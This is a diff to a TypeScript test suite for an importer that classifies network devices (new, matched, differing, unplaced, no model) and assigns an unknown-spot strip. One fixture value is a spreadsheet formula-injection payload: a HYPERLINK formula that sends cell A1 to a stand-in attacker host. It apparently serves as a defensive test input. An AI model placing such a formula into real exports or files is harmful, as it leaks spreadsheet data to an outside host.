@@ -69,9 +69,11 @@ describe('classification', () => {
     expect(by('new')).toEqual(['sw-02', `'=HYPERLINK("http://evil.example/?x="&A1)`]);
     expect(by('match')).toEqual(['sw-01']);
     expect(by('differ')).toEqual(['fw-01']);
-    // core-01's model is in the catalogue but its unit is taken: it keeps the model and goes on the canvas.
+    // core-01's model is in the catalogue but its unit is taken: it keeps the model and goes in R1's spot-unknown strip.
     expect(by('unplaced')).toEqual(['core-01']);
     expect(plan.items.find((i) => i.name === 'core-01')!.model?.model).toBeTruthy();
+    expect(plan.items.find((i) => i.name === 'core-01')!.spotUnknownIn).toBeTruthy();
+    expect(plan.items.find((i) => i.name === 'wifi-ap-3')!.spotUnknownIn).toBeUndefined();
     expect(by('nomodel')).toEqual(['wifi-ap-3', 'Core-Switch-2']);
     expect(by('skipped')).toEqual(['sw-01']);
     expect(plan.counts).toEqual({ new: 2, match: 1, differ: 1, unplaced: 1, nomodel: 2, skipped: 1 });
